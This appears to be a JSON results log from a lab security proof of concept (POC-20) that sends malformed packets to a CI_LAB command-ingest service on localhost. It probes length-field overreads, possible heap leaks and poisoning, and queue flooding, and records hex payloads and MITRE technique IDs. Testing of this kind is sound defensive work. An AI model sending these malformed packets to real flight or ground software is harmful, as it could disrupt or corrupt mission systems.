@@ -1,0 +1,72 @@
+{
+  "poc_id": "POC-20",
+  "finding_id": "CS-03",
+  "name": "CI_LAB Malformed Packet — Self-Reported Size Abuse",
+  "mitre": [
+    "T1499.002",
+    "T1203",
+    "T1565.001"
+  ],
+  "sparta": [
+    "EX-0001.02",
+    "IMP-0001"
+  ],
+  "started": "2026-05-04T18:11:48.401446",
+  "baseline_sent": true,
+  "undersized_sent": true,
+  "overread_results": {
+    "obvious": true,
+    "edge_case": true
+  },
+  "primary_only_sent": true,
+  "giant_results": {
+    "small_claim": true,
+    "near_max": true
+  },
+  "flood_sent": 50,
+  "flood_rate_pps": 91859.5,
+  "success": true,
+  "log": [
+    "[2026-05-04 18:11:48.401] POC-20 (CS-03) — CI_LAB Malformed Packet Injection",
+    "[2026-05-04 18:11:48.401] Target: 127.0.0.1:1234",
+    "[2026-05-04 18:11:48.401] ============================================================",
+    "[2026-05-04 18:11:48.401] PHASE A — Baseline valid NOOP packet",
+    "[2026-05-04 18:11:48.401] ============================================================",
+    "[2026-05-04 18:11:48.401]   [SENT] valid NOOP (DataLength=1) — 8 bytes  hex=1884c00100010000...",
+    "[2026-05-04 18:11:48.506] \n============================================================",
+    "[2026-05-04 18:11:48.506] PHASE B — Undersized: DataLength=0 (no secondary header claimed)",
+    "[2026-05-04 18:11:48.506] ============================================================",
+    "[2026-05-04 18:11:48.506] [*] CFE_MSG_CommandHeader_t min size = 8 bytes",
+    "[2026-05-04 18:11:48.506] [*] DataLength=0 → MsgSize=1 → CI_LAB may forward 1-byte SB message",
+    "[2026-05-04 18:11:48.506]   [SENT] DataLength=0 (undersized) — 8 bytes  hex=1884c00a00000000...",
+    "[2026-05-04 18:11:48.611] \n============================================================",
+    "[2026-05-04 18:11:48.611] PHASE C — Overread: claim DataLength=100 but send only 9 bytes total",
+    "[2026-05-04 18:11:48.611] ============================================================",
+    "[2026-05-04 18:11:48.611] [*] CI_LAB checks: MsgSize(=101) > SourceSize(=9) → returns error",
+    "[2026-05-04 18:11:48.611] [*] This confirms the check catches clear-cut overreads",
+    "[2026-05-04 18:11:48.611] [*] But: MsgSize(=50) with SourceSize(=9) → also caught",
+    "[2026-05-04 18:11:48.611] [*] Edge: MsgSize(=8) with SourceSize(=9) → ACCEPTED, SB gets 8+6=14 bytes",
+    "[2026-05-04 18:11:48.611] [*]   SB buffer[14:8+6] = uninitialised heap bytes (potential info leak)",
+    "[2026-05-04 18:11:48.611]   [SENT] DataLength=100 with 9-byte packet (overread, expect reject) — 8 bytes  hex=1884c01400640000...",
+    "[2026-05-04 18:11:48.612]   [SENT] DataLength=7 (claims 8b), actual 12b — extra bytes: DEADBEAF — 12 bytes  hex=1884c01500070000deadbeaf...",
+    "[2026-05-04 18:11:48.612] [*] If CI_LAB accepts: SB buffer contains 0xDEADBEAF appended (heap-poisoned)",
+    "[2026-05-04 18:11:48.716] \n============================================================",
+    "[2026-05-04 18:11:48.716] PHASE D — Zero-payload: primary header only (6 bytes), no secondary header",
+    "[2026-05-04 18:11:48.716] ============================================================",
+    "[2026-05-04 18:11:48.716]   [SENT] 6-byte primary-only (no sec_hdr): 1884c01e0000",
+    "[2026-05-04 18:11:48.820] \n============================================================",
+    "[2026-05-04 18:11:48.820] PHASE E — Giant DataLength claim: DataLength=761 with 9-byte actual",
+    "[2026-05-04 18:11:48.820] ============================================================",
+    "[2026-05-04 18:11:48.820] [*] MAX_INGEST=768, so OS_SocketRecvFrom receives max 768 bytes",
+    "[2026-05-04 18:11:48.820] [*] If DataLength+1 > SourceSize → reject (correct)",
+    "[2026-05-04 18:11:48.820] [*] If DataLength+1 ≤ SourceSize AND SourceSize < MAX_INGEST → pass",
+    "[2026-05-04 18:11:48.820]   [SENT] DataLength=761 claim with 9-byte packet — 8 bytes  hex=1884c02802f90000...",
+    "[2026-05-04 18:11:48.820]   [SENT] Near-max valid packet (767 bytes) — 767 bytes  hex=1884c02902f90000aaaaaaaaaaaaaaaaaaaaaaaa...",
+    "[2026-05-04 18:11:48.923] \n============================================================",
+    "[2026-05-04 18:11:48.923] PHASE F — Queue flood: 50 malformed packets (queue depth=10)",
+    "[2026-05-04 18:11:48.923] ============================================================",
+    "[2026-05-04 18:11:48.923] [*] CI_LAB_PLATFORM_MAX_INGEST_PKTS=10; exceeding causes allocation failures",
+    "[2026-05-04 18:11:48.924] [+] Flood: 50/50 sent in 0.001s (91859 pkt/s)",
+    "[2026-05-04 18:11:48.924] [*] CI_LAB EVS should log CFE_SB_BUF_ALOC_ERR if queue overflowed"
+  ]
+}
